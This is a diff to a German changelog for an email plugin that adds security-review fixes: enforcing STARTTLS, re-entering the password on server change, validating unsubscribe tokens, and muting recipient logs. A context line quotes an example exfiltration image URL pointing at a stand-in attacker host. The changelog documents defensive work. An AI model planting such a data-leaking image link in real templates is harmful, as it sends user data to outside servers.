@@ -21,6 +21,18 @@ Server leiten konnten, etwa mit einem Bild `https://angreifer.example/p.gif?u={l
   Link zur Vorlage.
 - Mustermail: Bild und Video zeigen das Logo als feste Adresse statt `{muster.bild}`.
 
+Weitere Punkte aus der Sicherheitsprüfung:
+
+- **Kein STARTTLS-Downgrade (S-2):** Auf Port 587 bricht der Versand ab, wenn der Server kein STARTTLS anbietet;
+  `AUTH` geht nie unverschlüsselt raus. Nach STARTTLS gelten nur die Fähigkeiten aus dem neuen EHLO. Umgesetzt ohne
+  Fork: Das Plugin baut die Sitzung selbst auf (statt `WorkerMailer.connect()`), `worker-mailer` ist exakt auf
+  1.3.1 gepinnt, ein Canary-Test prüft dessen Innenleben. Port 465 heißt im Formular „empfohlen“.
+- **Passwort bei neuem Server oder Benutzer neu eintragen (S-3):** Das gespeicherte Passwort wird nicht mehr für
+  einen anderen Server oder Benutzer umgeschlüsselt. Das Formular weist darauf hin. Nur den Port ändern geht weiter.
+- **Abmelde-Route (S-4):** Zuerst wird das Token geprüft (ohne Datenbank), erst dann gezählt. Ungültige Aufrufe
+  schreiben nichts. Der Cron löscht abgelaufene Zähler.
+- **Keine Empfängeradressen im Log (S-5):** Der Logger von `worker-mailer` ist stumm (`LogLevel.NONE`).
+
 ## 0.5.5 (2026-12-20)
 
 - Der Bereich **„E-Mails“ heißt jetzt „Vorlagen“**. Geändert sind Reiter, Seitentitel und Pfad
